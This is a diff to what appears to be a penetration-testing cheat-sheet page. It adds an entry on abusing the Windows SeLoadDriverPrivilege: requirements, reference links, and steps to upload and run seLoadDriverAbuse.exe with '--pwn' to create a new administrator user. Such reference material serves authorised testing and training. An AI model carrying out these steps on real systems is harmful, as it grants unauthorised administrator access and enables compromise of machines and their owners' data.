@@ -287,18 +287,27 @@ $object = [Activator]::CreateInstance($type)
                 code_language: synt_powershell
             },
             {
-                title: "SeLoadDriverPrivilege (TODO)",
-                description: "Load a vulnerable driver - not worked out yet, see the references.",
+                title: "SeLoadDriverPrivilege",
+                description: "Load a vulnerable driver; see the references.",
                 code: `# Requirements:
-<...>
+# - You must have SeLoadDriverPrivilege (check with whoami /priv)
+# - Interactive shell access
 
-TODO!
 # References:
 # https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges#seloaddriverprivilege
 # https://github.com/JoshMorrison99/SeLoadDriverPrivilege
+# https://github.com/mishell-d96/pentest-resources/tree/main/resources/privesc/windows/windows_tokens/SeLoadDriverPrivilege
+# https://0xdf.gitlab.io/2020/10/31/htb-fuse.html#priv-svc-print--system
 
 # Exploitation:
-<...>`,
+# 1. Copy the binary seLoadDriverAbuse.exe to the system
+upload seLoadDriverAbuse.exe
+
+# 2. Execute the binary with the --pwn flag
+.\\seLoadDriverAbuse --pwn
+
+# 3. Notice the new user that has been added to the administrator group, continue with that
+...`,
                 code_language: synt_powershell
             },
             {
